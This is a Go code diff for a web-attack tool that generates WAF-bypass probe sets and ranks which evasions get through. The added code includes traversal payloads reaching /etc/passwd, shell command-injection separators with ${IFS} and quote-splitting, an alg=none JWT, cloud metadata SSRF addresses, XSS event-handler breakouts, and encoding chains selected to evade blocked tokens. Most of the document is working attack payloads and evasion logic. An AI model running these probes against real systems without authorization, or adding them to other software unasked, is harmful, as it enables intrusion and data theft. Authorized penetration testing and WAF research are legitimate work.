@@ -3,6 +3,7 @@ package payload
 import (
 	"fmt"
 	"net/http"
+	"sort"
 	"strings"
 )
 
@@ -10,13 +11,15 @@ import (
 type DifferentialProbe struct {
 	ID          string            `json:"id"`
 	Label       string            `json:"label"`
-	Layer       string            `json:"layer"` // baseline|tag_structure|quote_escape|event_handler|encoding|transport|protocol
+	Layer       string            `json:"layer"` // baseline|atomic_char|tag_structure|quote_escape|event_handler|encoding|transport|header_override|custom|adaptive_bypass
 	Method      string            `json:"method"`
-	ParamIn     string            `json:"param_in"` // query|form|json|header
+	ParamIn     string            `json:"param_in"` // query|form|json|multipart|hpp|cookie|path_param|xml|header
+	Framing     string            `json:"framing,omitempty"`
 	Payload     string            `json:"payload"`
 	ContentType string            `json:"content_type,omitempty"`
 	Headers     map[string]string `json:"headers,omitempty"`
 	TokenTested string            `json:"token_tested,omitempty"`
+	ReplayHint  string            `json:"replay_hint,omitempty"`
 }
 
 // ProbeResult captures the observed HTTP response characteristics for one DifferentialProbe.
@@ -31,6 +34,21 @@ type ProbeResult struct {
 	BodySnippet   string            `json:"body_snippet,omitempty"`
 }
 
+// BypassCandidate records a validated or accepted differential bypass layer discovered during probing.
+type BypassCandidate struct {
+	Technique   string `json:"technique"`
+	Layer       string `json:"layer"`
+	TokenTested string `json:"token_tested,omitempty"`
+	StatusCode  int    `json:"status_code"`
+	ParamIn     string `json:"param_in,omitempty"`
+	Framing     string `json:"framing,omitempty"`
+	Encoding    string `json:"encoding,omitempty"`
+	ContentType string `json:"content_type,omitempty"`
+	HeaderTrick string `json:"header_trick,omitempty"`
+	ReplayHint  string `json:"replay_hint,omitempty"`
+	Reflected   bool   `json:"reflected,omitempty"`
+}
+
 // BypassOracleReport summarizes which tokens/layers were blocked vs accepted and recommends next steps.
 type BypassOracleReport struct {
 	DetectedWAF           string              `json:"detected_waf,omitempty"`
@@ -42,9 +60,139 @@ type BypassOracleReport struct {
 	WinningContentType    string              `json:"winning_content_type,omitempty"`
 	WinningHeaderTrick    string              `json:"winning_header_trick,omitempty"`
 	WinningProbe          *ProbeResult        `json:"winning_probe,omitempty"`
+	WinningBypasses       []BypassCandidate   `json:"winning_bypasses,omitempty"`
 	RecommendedTransforms []string            `json:"recommended_transforms,omitempty"`
 	RecommendedPayloads   []AdaptiveCandidate `json:"recommended_payloads,omitempty"`
 	Summary               string              `json:"summary"`
+}
+
+// BuildAtomicConstraintProbes generates a minimal, domain-agnostic atomic character &
+// HTTP framing profiler grid. Instead of guessing static attack strings, it measures:
+//  1. Which individual delimiters survive unblocked and unescaped (", ', <, >, (, ), `, {, }, ;, /, $, \)
+//  2. Which HTTP transport framings the endpoint accepts without WAF rejection (form, json, multipart, hpp, cookie, path_param, xml, method override)
+func BuildAtomicConstraintProbes(baseValue, nonce string) []DifferentialProbe {
+	if nonce == "" {
+		nonce = "ax9k2"
+	}
+	base := strings.TrimSpace(baseValue)
+	if base == "" {
+		base = "1"
+	}
+	probes := []DifferentialProbe{
+		{ID: "base", Label: "Baseline clean canary", Layer: "baseline", Method: "GET", ParamIn: "query", Payload: "axbase_" + nonce, TokenTested: "baseline"},
+	}
+	atomChars := []struct {
+		id string
+		ch string
+	}{
+		{"dq", `"`}, {"sq", `'`}, {"lt", `<`}, {"gt", `>`},
+		{"lp", `(`}, {"rp", `)`}, {"bt", "`"}, {"lb", `{`},
+		{"rb", `}`}, {"semi", `;`}, {"sl", `/`}, {"dlr", `$`}, {"bs", `\`},
+	}
+	for _, ac := range atomChars {
+		probes = append(probes, DifferentialProbe{
+			ID:          "atom_" + ac.id,
+			Label:       "Atomic delimiter survival (" + ac.ch + ")",
+			Layer:       "atomic_char",
+			Method:      "GET",
+			ParamIn:     "query",
+			Framing:     "query",
+			Payload:     "ax" + ac.ch + nonce,
+			TokenTested: ac.ch,
+		})
+	}
+	// Transport & parser framing checks with a harmless bracket canary
+	frameProbeVal := "ax<" + nonce + ">"
+	probes = append(probes,
+		DifferentialProbe{ID: "frame_form", Label: "POST form-urlencoded transport", Layer: "transport", Method: "POST", ParamIn: "form", Framing: "form", Payload: frameProbeVal, ContentType: "application/x-www-form-urlencoded", TokenTested: "POST_form", ReplayHint: "Send parameter inside POST application/x-www-form-urlencoded body"},
+		DifferentialProbe{ID: "frame_json", Label: "POST JSON body transport", Layer: "transport", Method: "POST", ParamIn: "json", Framing: "json", Payload: frameProbeVal, ContentType: "application/json", TokenTested: "POST_json", ReplayHint: "Send parameter inside JSON body"},
+		DifferentialProbe{ID: "frame_multipart", Label: "POST multipart/form-data transport", Layer: "transport", Method: "POST", ParamIn: "multipart", Framing: "multipart", Payload: frameProbeVal, ContentType: "multipart/form-data", TokenTested: "POST_multipart", ReplayHint: "Send parameter as multipart/form-data field"},
+		DifferentialProbe{ID: "frame_hpp", Label: "HTTP Parameter Pollution duplicate query key", Layer: "transport", Method: "GET", ParamIn: "hpp", Framing: "hpp", Payload: frameProbeVal, TokenTested: "HPP_duplicate", ReplayHint: "Duplicate parameter (?p=base&p=PAYLOAD)"},
+		DifferentialProbe{ID: "frame_cookie", Label: "Cookie carrier fallback", Layer: "transport", Method: "GET", ParamIn: "cookie", Framing: "cookie", Payload: frameProbeVal, TokenTested: "Cookie_carrier", ReplayHint: "Pass parameter inside Cookie header (for $_REQUEST/Cookie fallback backends)"},
+		DifferentialProbe{ID: "frame_path_semi", Label: "Servlet/Spring path parameter normalization", Layer: "transport", Method: "GET", ParamIn: "path_param", Framing: "path_param", Payload: base + ";v=" + nonce, TokenTested: "path_semicolon", ReplayHint: "Append ;param=val path segment"},
+		DifferentialProbe{ID: "frame_xml", Label: "XML request body carrier", Layer: "transport", Method: "POST", ParamIn: "xml", Framing: "xml", Payload: "ax_" + nonce, ContentType: "application/xml", TokenTested: "POST_xml", ReplayHint: "Submit payload wrapped in XML element"},
+		DifferentialProbe{ID: "frame_method_override", Label: "X-HTTP-Method-Override PUT", Layer: "header_override", Method: "POST", ParamIn: "form", Framing: "form", Payload: frameProbeVal, ContentType: "application/x-www-form-urlencoded", Headers: map[string]string{"X-HTTP-Method-Override": "PUT"}, TokenTested: "X-HTTP-Method-Override", ReplayHint: "POST with X-HTTP-Method-Override: PUT"},
+	)
+	return probes
+}
+
+// SelectAdaptiveTransformTracks dynamically builds ordered encoding pipelines from
+// observed blocked tokens, surviving delimiters, and vulnerability class instead of
+// cycling a fixed static array.
+func SelectAdaptiveTransformTracks(blockedTokens []string, survivingChars string, vulnClass string) [][]string {
+	blocked := map[string]bool{}
+	for _, bt := range blockedTokens {
+		blocked[strings.ToLower(strings.TrimSpace(bt))] = true
+	}
+	cls := strings.ToLower(strings.TrimSpace(vulnClass))
+	hasSurv := func(ch string) bool {
+		return survivingChars == "" || strings.Contains(survivingChars, ch)
+	}
+
+	var tracks [][]string
+	addTrack := func(seq ...string) {
+		if len(seq) == 0 {
+			return
+		}
+		key := strings.Join(seq, "|")
+		for _, ex := range tracks {
+			if strings.Join(ex, "|") == key {
+				return
+			}
+		}
+		tracks = append(tracks, seq)
+	}
+
+	// Class & block-driven prioritization
+	switch cls {
+	case "sqli":
+		addTrack("sql_versioned")
+		addTrack("whitespace_tab_nl")
+		if blocked["'"] || blocked[`"`] || !hasSurv("'") {
+			addTrack("sql_hex")
+			addTrack("sql_char")
+		}
+		addTrack("chunked_comment")
+		addTrack("json_unicode")
+		addTrack("double_url")
+	case "traversal", "lfi", "path_traversal":
+		addTrack("path_semicolon")
+		addTrack("double_url")
+		addTrack("overlong_utf8")
+		addTrack("url_full_hex")
+	case "cmdi", "rce":
+		addTrack("whitespace_tab_nl")
+		addTrack("double_url")
+		addTrack("url_full_hex")
+		addTrack("case_alt")
+	case "xxe":
+		addTrack("utf16be_bom")
+		addTrack("xml_entity_hex")
+		addTrack("double_url")
+	default:
+		if blocked["<script>"] || blocked["<"] || !hasSurv("<") {
+			addTrack("json_unicode")
+			addTrack("double_url")
+			addTrack("html_entity")
+			addTrack("html_entity_dec")
+		}
+		if blocked["("] || blocked[")"] || !hasSurv("(") {
+			addTrack("js_unicode")
+			addTrack("js_fromcharcode")
+			addTrack("js_octal")
+		}
+		if blocked[`"`] || blocked[`'`] || !hasSurv(`"`) {
+			addTrack("css_hex")
+			addTrack("url_full_hex")
+		}
+		addTrack("double_url")
+		addTrack("url", "case_alt")
+		addTrack("unicode_fullwidth")
+		addTrack("tab_split")
+		addTrack("oversize_json_pad")
+		addTrack("url_case_mix")
+	}
+	return tracks
 }
 
 // BuildDifferentialProbeSet generates a compact, non-destructive token-isolating probe grid
@@ -89,6 +237,39 @@ func BuildDifferentialProbeSet(domain, vulnClass, baseValue, nonce string) []Dif
 			{ID: "imds_v6", Label: "IPv6-mapped IMDS", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: "http://[::ffff:169.254.169.254]/latest/meta-data/", TokenTested: "[::ffff:169.254.169.254]"},
 			{ID: "loopback_short", Label: "Short loopback 127.1", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: "http://127.1/" + nonce, TokenTested: "127.1"},
 		}
+	case "traversal", "lfi", "path_traversal":
+		return []DifferentialProbe{
+			{ID: "base", Label: "Baseline filename", Layer: "baseline", Method: "GET", ParamIn: "query", Payload: "index.html", TokenTested: "baseline"},
+			{ID: "dotdot_plain", Label: "Plain ../ traversal", Layer: "tag_structure", Method: "GET", ParamIn: "query", Payload: "../../etc/passwd", TokenTested: "../"},
+			{ID: "dotdot_semicolon", Label: "Servlet ..;/ normalization bypass", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: "..;/..;/etc/passwd", TokenTested: "path_semicolon"},
+			{ID: "double_dot_strip", Label: "Non-recursive filter ....// bypass", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: "....//....//etc/passwd", TokenTested: "....//"},
+			{ID: "double_url_dot", Label: "Double URL encoded %252e%252e%252f", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: "%252e%252e%252f%252e%252e%252fetc/passwd", TokenTested: "double_url"},
+			{ID: "overlong_utf8_dot", Label: "Overlong UTF-8 /%c0%af", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: TransformWebPayload("/etc/passwd", "overlong_utf8"), TokenTested: "overlong_utf8"},
+		}
+	case "cmdi", "rce":
+		return []DifferentialProbe{
+			{ID: "base", Label: "Baseline alphanumeric value", Layer: "baseline", Method: "GET", ParamIn: "query", Payload: base, TokenTested: "baseline"},
+			{ID: "semi_id", Label: "Semicolon separator", Layer: "tag_structure", Method: "GET", ParamIn: "query", Payload: base + ";echo " + nonce, TokenTested: ";"},
+			{ID: "pipe_id", Label: "Pipe separator", Layer: "tag_structure", Method: "GET", ParamIn: "query", Payload: base + "|echo " + nonce, TokenTested: "|"},
+			{ID: "subshell_id", Label: "Subshell $() separator", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: base + "$(echo " + nonce + ")", TokenTested: "$()"},
+			{ID: "ifs_spaceless", Label: "Spaceless ${IFS} injection", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: base + ";echo${IFS}" + nonce, TokenTested: "${IFS}"},
+			{ID: "quote_split_kw", Label: "Shell quote-split keyword", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: base + ";e'c'h'o'${IFS}" + nonce, TokenTested: "quote_split"},
+			{ID: "post_json_cmd", Label: "POST JSON body separator", Layer: "transport", Method: "POST", ParamIn: "json", Payload: base + "|echo${IFS}" + nonce, ContentType: "application/json", TokenTested: "POST_json"},
+		}
+	case "graphql":
+		return []DifferentialProbe{
+			{ID: "base", Label: "Typename minimal query", Layer: "baseline", Method: "POST", ParamIn: "json", ContentType: "application/json", Payload: `{"query":"{__typename}"}`, TokenTested: "baseline"},
+			{ID: "introspect", Label: "Standard __schema introspection", Layer: "tag_structure", Method: "POST", ParamIn: "json", ContentType: "application/json", Payload: `{"query":"{__schema{types{name}}}"}`, TokenTested: "__schema"},
+			{ID: "alias_batch", Label: "Aliased multi-op batch query", Layer: "encoding", Method: "POST", ParamIn: "json", ContentType: "application/json", Payload: `{"query":"query{a1:__typename a2:__typename}"}`, TokenTested: "alias_batch"},
+			{ID: "get_query", Label: "HTTP GET GraphQL bypass", Layer: "transport", Method: "GET", ParamIn: "query", Payload: `{__schema{types{name}}}`, TokenTested: "GET_query"},
+			{ID: "form_graphql", Label: "Form-urlencoded GraphQL bypass", Layer: "transport", Method: "POST", ParamIn: "form", ContentType: "application/x-www-form-urlencoded", Payload: `{__typename}`, TokenTested: "POST_form"},
+		}
+	case "jwt":
+		return []DifferentialProbe{
+			{ID: "base", Label: "Standard Bearer control", Layer: "baseline", Method: "GET", ParamIn: "header", Payload: base, TokenTested: "baseline"},
+			{ID: "alg_none", Label: "Unsecured JWT alg=none header", Layer: "encoding", Method: "GET", ParamIn: "header", Payload: "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxIn0.", TokenTested: "alg_none"},
+			{ID: "kid_devnull", Label: "JWT kid path traversal probe", Layer: "encoding", Method: "GET", ParamIn: "header", Payload: `../../../dev/null`, TokenTested: "kid_traversal"},
+		}
 	case "auth_bypass", "api":
 		if dom == "api" || cls == "auth_bypass" {
 			return []DifferentialProbe{
@@ -111,8 +292,10 @@ func BuildDifferentialProbeSet(domain, vulnClass, baseValue, nonce string) []Dif
 		{ID: "ontoggle_alt", Label: "Alternative event (<details ontoggle>)", Layer: "event_handler", Method: "GET", ParamIn: "query", Payload: `"><details open ontoggle="top['con'+'firm']('` + nonce + `')">`, TokenTested: `ontoggle=`},
 		{ID: "onfocus_alt", Label: "Alternative event (<input autofocus onfocus>)", Layer: "event_handler", Method: "GET", ParamIn: "query", Payload: `"><input autofocus onfocus="document.title='` + nonce + `'">`, TokenTested: `onfocus=`},
 		{ID: "onbegin_svg", Label: "Alternative event (<svg><animate onbegin>)", Layer: "event_handler", Method: "GET", ParamIn: "query", Payload: `"><svg><animate onbegin="document.title='` + nonce + `'" attributeName=x dur=1s>`, TokenTested: `onbegin=`},
+		{ID: "popover_alt", Label: "HTML5 popover onbeforetoggle", Layer: "event_handler", Method: "GET", ParamIn: "query", Payload: `<button popovertarget=x_` + nonce + `>x</button><div popover id=x_` + nonce + ` onbeforetoggle="document.title='` + nonce + `'">`, TokenTested: `onbeforetoggle=`},
 		{ID: "post_form_alt", Label: "POST form body transport move", Layer: "transport", Method: "POST", ParamIn: "form", Payload: `"><details open ontoggle="document.title='` + nonce + `'">`, ContentType: "application/x-www-form-urlencoded", TokenTested: `POST_form`},
 		{ID: "post_json_esc", Label: "POST JSON unicode escape", Layer: "encoding", Method: "POST", ParamIn: "json", Payload: TransformWebPayload(`"><details open ontoggle="document.title='`+nonce+`'">`, "json_unicode"), ContentType: "application/json", TokenTested: `json_unicode`},
+		{ID: "dbl_url_tag", Label: "Double URL encoded angle breakout", Layer: "encoding", Method: "GET", ParamIn: "query", Payload: TransformWebPayload(`"><svg/onload=confirm(1)>`, "double_url"), TokenTested: `double_url`},
 	}
 }
 
@@ -139,6 +322,14 @@ func AnalyzeBypassResponses(domain, vulnClass string, baseline ProbeResult, prob
 	blockedSeen := map[string]bool{}
 	survivingSeen := map[string]bool{}
 
+	type rankedWin struct {
+		score int
+		pr    ProbeResult
+		cand  BypassCandidate
+	}
+	var rankedWins []rankedWin
+	winSeen := map[string]bool{}
+
 	for _, pr := range probes {
 		if pr.WAFVendor != "" && rep.DetectedWAF == "" {
 			rep.DetectedWAF = pr.WAFVendor
@@ -160,36 +351,84 @@ func AnalyzeBypassResponses(domain, vulnClass string, baseline ProbeResult, prob
 				survivingSeen[tok] = true
 				rep.SurvivingTokens = append(rep.SurvivingTokens, tok)
 			}
-			// Check if an alternative layer/evasion probe actually passed where naive tokens fail or directly survived unescaped.
-			isAlternative := pr.Probe.Layer == "event_handler" || pr.Probe.Layer == "encoding" || pr.Probe.Layer == "transport" || pr.Probe.Layer == "header_override"
+			// Check if an alternative/adaptive layer/evasion probe passed where naive tokens fail or survived cleanly.
+			isAlternative := pr.Probe.Layer == "event_handler" || pr.Probe.Layer == "encoding" || pr.Probe.Layer == "transport" || pr.Probe.Layer == "header_override" || pr.Probe.Layer == "adaptive_bypass" || pr.Probe.Layer == "custom"
 			if isAlternative && (pr.ReflectedRaw || !pr.BlockedByWAF) {
-				if !rep.BypassDiscovered {
-					cp := pr
-					rep.BypassDiscovered = true
-					rep.WinningProbe = &cp
-					rep.WinningTechnique = fmt.Sprintf("%s:%s", pr.Probe.Layer, pr.Probe.ID)
-					rep.WinningContentType = pr.Probe.ContentType
-					if pr.Probe.Layer == "encoding" {
-						rep.WinningEncoding = pr.Probe.TokenTested
-					}
+				tech := fmt.Sprintf("%s:%s", pr.Probe.Layer, pr.Probe.ID)
+				if !winSeen[tech] {
+					winSeen[tech] = true
+					hdrTrick := ""
 					for hk, hv := range pr.Probe.Headers {
-						rep.WinningHeaderTrick = fmt.Sprintf("%s: %s", hk, hv)
+						hdrTrick = fmt.Sprintf("%s: %s", hk, hv)
 						break
 					}
+					enc := ""
+					if pr.Probe.Layer == "encoding" {
+						enc = pr.Probe.TokenTested
+					}
+					framing := pr.Probe.Framing
+					if framing == "" {
+						framing = pr.Probe.ParamIn
+					}
+					score := 10
+					if pr.ReflectedRaw {
+						score += 40
+					}
+					if pr.ReflectedHTML {
+						score += 15
+					}
+					if pr.Probe.Layer == "event_handler" || pr.Probe.Layer == "custom" {
+						score += 20
+					} else if pr.Probe.Layer == "encoding" || pr.Probe.Layer == "transport" {
+						score += 12
+					}
+					rankedWins = append(rankedWins, rankedWin{
+						score: score,
+						pr:    pr,
+						cand: BypassCandidate{
+							Technique:   tech,
+							Layer:       pr.Probe.Layer,
+							TokenTested: tok,
+							StatusCode:  pr.StatusCode,
+							ParamIn:     pr.Probe.ParamIn,
+							Framing:     framing,
+							Encoding:    enc,
+							ContentType: pr.Probe.ContentType,
+							HeaderTrick: hdrTrick,
+							ReplayHint:  pr.Probe.ReplayHint,
+							Reflected:   pr.ReflectedRaw,
+						},
+					})
 				}
 			}
 		}
 	}
+	if len(rankedWins) > 0 {
+		sort.SliceStable(rankedWins, func(i, j int) bool {
+			return rankedWins[i].score > rankedWins[j].score
+		})
+		top := rankedWins[0]
+		cp := top.pr
+		rep.BypassDiscovered = true
+		rep.WinningProbe = &cp
+		rep.WinningTechnique = top.cand.Technique
+		rep.WinningContentType = top.cand.ContentType
+		rep.WinningEncoding = top.cand.Encoding
+		rep.WinningHeaderTrick = top.cand.HeaderTrick
+		for _, rw := range rankedWins {
+			rep.WinningBypasses = append(rep.WinningBypasses, rw.cand)
+		}
+	}
 
-	// Recommend encoding transforms based on what blocked vs what survived
-	if blockedSeen["<script>"] || blockedSeen["onerror="] || blockedSeen["\""] {
-		rep.RecommendedTransforms = append(rep.RecommendedTransforms, "json_unicode", "double_url", "case_alt")
-	}
-	if blockedSeen["AND 1=1"] {
-		rep.RecommendedTransforms = append(rep.RecommendedTransforms, "sql_versioned", "double_url", "chunked_comment")
-	}
-	if len(rep.RecommendedTransforms) == 0 {
-		rep.RecommendedTransforms = []string{"double_url", "json_unicode", "tab_split"}
+	// Derive recommended encoding transforms dynamically from observed blocked/surviving tokens
+	survJoined := strings.Join(rep.SurvivingTokens, "")
+	for _, seq := range SelectAdaptiveTransformTracks(rep.BlockedTokens, survJoined, vulnClass) {
+		if len(seq) > 0 {
+			rep.RecommendedTransforms = append(rep.RecommendedTransforms, strings.Join(seq, "->"))
+		}
+		if len(rep.RecommendedTransforms) >= 6 {
+			break
+		}
 	}
 
 	wafArg := rep.DetectedWAF
@@ -201,6 +440,7 @@ func AnalyzeBypassResponses(domain, vulnClass string, baseline ProbeResult, prob
 		WAFVendor:      wafArg,
 		CSPHeader:      cspHeader,
 		SurvivingChars: strings.Join(rep.SurvivingTokens, ""),
+		BlockedTokens:  rep.BlockedTokens,
 	})
 
 	switch {
